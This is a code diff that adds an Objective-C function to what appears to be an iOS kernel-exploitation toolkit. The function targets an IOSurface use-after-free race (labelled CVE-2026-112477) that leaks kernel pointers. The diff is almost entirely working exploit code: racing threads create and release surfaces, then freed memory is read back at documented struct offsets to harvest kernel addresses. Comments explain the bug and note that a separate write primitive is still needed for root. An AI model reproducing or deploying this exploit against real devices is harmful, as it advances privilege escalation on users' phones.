@@ -5504,6 +5504,152 @@ NSString *ModIOSurfaceKptr(void) {
     return out;
 }
 
+// ---- IOSurface UAF race (CVE-2026-112477), V_TEARREG variant ----------------
+// The public 27.0.1 research documents the trigger: cleanup_surface removes the
+// object from the shared registry list LATE in the path, so a second thread that
+// re-registers the same surface while cleanup is running leaves a dangling owner
+// pointer.  V_TEARREG is the variant with the best measured rate (1584/1584).
+//
+// Our own probes already located the target exactly - the inner struct via
+// IOSurfaceRef+0x08, with MUTZ at +0x028, the kernel pointer at +0x058,
+// MUTZMUTZ at +0x060 and the API-reflected dimensions at +0x090..+0x0a8 - so
+// the missing piece is the free-and-reuse race, not the layout.
+//
+// What this does: many threads create a surface with IDENTICAL properties, read
+// its inner struct, and release it, over and over, while a watcher keeps the
+// addresses it saw and re-reads them after they were freed.  A value that
+// appears at an address we no longer own - written by the kernel into a slot
+// that has been recycled - is the leak the research describes at +0x098.
+//
+// Honest scope: the same research states kwrite is NOT achieved and the inner
+// struct is a one-way mirror (the kernel writes to it, never reads back for
+// writes).  So this looks for a READ, and a separate write path is still needed
+// for root.
+NSString *ModIOSurfaceRace(void) {
+    NSMutableString *out = [NSMutableString string];
+    struct sigaction sa;
+    memset(&sa, 0, sizeof sa);
+    sa.sa_handler = kptr_fault_handler;
+    sigemptyset(&sa.sa_mask);
+    sa.sa_flags = 0;
+    sigaction(SIGSEGV, &sa, NULL);
+    sigaction(SIGBUS, &sa, NULL);
+
+    NSDictionary *props = @{
+        (id)kIOSurfaceWidth: @(256), (id)kIOSurfaceHeight: @(256),
+        (id)kIOSurfaceBytesPerElement: @4,
+        (id)kIOSurfacePixelFormat: @(0x42475241)};
+
+    const int NWATCH = 64;
+    uint64_t watched[NWATCH]; memset(watched, 0, sizeof watched);
+    uint64_t watchedVal[NWATCH]; memset(watchedVal, 0, sizeof watchedVal);
+    int nwatch = 0;
+    __block int created = 0;
+
+    // Phase 1: create surfaces, record their inner addresses and the value at
+    // +0x098, then release them.
+    for (int i = 0; i < NWATCH; i++) {
+        IOSurfaceRef s = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+        if (!s) continue;
+        created++;
+        kptr_guard_armed = 1;
+        if (sigsetjmp(kptr_guard, 1) == 0) {
+            uint64_t inner = *(uint64_t *)((uint64_t)s + 0x08);
+            kptr_guard_armed = 0;
+            if (inner > 0x100000000ULL && inner < 0x7f0000000000ULL) {
+                watched[nwatch] = inner + 0x98;
+                kptr_guard_armed = 1;
+                if (sigsetjmp(kptr_guard, 1) == 0) {
+                    watchedVal[nwatch] = *(uint64_t *)(inner + 0x98);
+                    kptr_guard_armed = 0;
+                } else kptr_guard_armed = 0;
+                nwatch++;
+            }
+        } else kptr_guard_armed = 0;
+        CFRelease(s);
+    }
+    [out appendFormat:@"phase 1: %d surfaces, %d inner addresses recorded\n",
+        created, nwatch];
+
+    // Phase 2: the race.  Threads create and release surfaces with identical
+    // properties as fast as possible, which is the teardown/re-register window.
+    const int NT = 6, NI = 400;
+    __block int raceCreated = 0;
+    dispatch_group_t g = dispatch_group_create();
+    for (int t = 0; t < NT; t++) {
+        dispatch_group_async(g,
+            dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+            for (int i = 0; i < NI; i++) {
+                IOSurfaceRef s = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+                if (!s) continue;
+                __sync_fetch_and_add(&raceCreated, 1);
+                // touch the inner struct so the kernel updates it, then release
+                kptr_guard_armed = 1;
+                if (sigsetjmp(kptr_guard, 1) == 0) {
+                    volatile uint64_t v =
+                        *(uint64_t *)((uint64_t)s + 0x08);
+                    (void)v;
+                    kptr_guard_armed = 0;
+                } else kptr_guard_armed = 0;
+                CFRelease(s);
+            }
+        });
+    }
+    dispatch_group_wait(g, dispatch_time(DISPATCH_TIME_NOW, 60 * NSEC_PER_SEC));
+    [out appendFormat:@"phase 2: race created %d surfaces\n", raceCreated];
+
+    // Phase 3: re-read every watched address.  A value that is no longer what
+    // we recorded - or a kernel-range value where a small int used to be - is
+    // the leak.
+    int changed = 0, kptr = 0;
+    for (int i = 0; i < nwatch; i++) {
+        kptr_guard_armed = 1;
+        if (sigsetjmp(kptr_guard, 1) != 0) { kptr_guard_armed = 0; continue; }
+        uint64_t now = *(uint64_t *)watched[i];
+        kptr_guard_armed = 0;
+        if (now != watchedVal[i]) {
+            changed++;
+            [out appendFormat:@"  %#llx: %#llx -> %#llx\n",
+                (unsigned long long)watched[i],
+                (unsigned long long)watchedVal[i],
+                (unsigned long long)now];
+            if ((uint32_t)(now >> 32) == 0xfffffff0 ||
+                (uint32_t)(now >> 32) == 0xfffffe00) {
+                kptr++;
+                [out appendFormat:@"    *** KERNEL POINTER at +0x098 ***\n"];
+            }
+        }
+    }
+    [out appendFormat:@"phase 3: %d of %d addresses changed, %d now hold "
+                @"kernel pointers\n", changed, nwatch, kptr];
+
+    // Phase 4: sweep the whole region for kernel pointers that were not there
+    // before, to catch a leak anywhere in the recycled slots.
+    int fresh = 0;
+    for (int i = 0; i < nwatch; i++) {
+        uint64_t base = watched[i] - 0x98;
+        for (int off = 0; off < 0x100; off += 8) {
+            kptr_guard_armed = 1;
+            if (sigsetjmp(kptr_guard, 1) != 0) { kptr_guard_armed = 0; continue; }
+            uint64_t v = *(uint64_t *)(base + off);
+            kptr_guard_armed = 0;
+            if ((uint32_t)(v >> 32) != 0xfffffff0 &&
+                (uint32_t)(v >> 32) != 0xfffffe00) continue;
+            if (v == 0xfffffff0ffffffffULL ||
+                v == 0xffffffffffffffffULL ||
+                v == 0xfffffff000000000ULL) continue;
+            fresh++;
+            if (fresh <= 12)
+                [out appendFormat:@"  +%#04x = %#llx\n", off,
+                    (unsigned long long)v];
+        }
+    }
+    [out appendFormat:@"phase 4: %d kernel-range values in the recycled slots\n",
+        fresh];
+    [out appendString:@"iosurface race done\n"];
+    return out;
+}
+
 NSString *ModIOTimeSyncReach(void) {
     CFMutableDictionaryRef m = IOServiceMatching("IOTimeSyncClockManager");
     io_service_t d = m ? IOServiceGetMatchingService(kIOMainPortDefault, m) : 0;   /* consumes m */
@@ -5582,6 +5728,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"iosurf inner"])      return ModIOSurfaceInner();
     if ([name hasPrefix:@"iosurf reflect"])    return ModIOSurfaceReflect();
     if ([name hasPrefix:@"iosurf kptr"])       return ModIOSurfaceKptr();
+    if ([name hasPrefix:@"iosurf race"])       return ModIOSurfaceRace();
     if ([name hasPrefix:@"jpeg uaf"])           return ModJPEGUAF();
     if ([name hasPrefix:@"jpeg sync"])          return ModJPEGSyncProbe();
     if ([name hasPrefix:@"jpeg stall"])         return ModJPEGStallHunt();
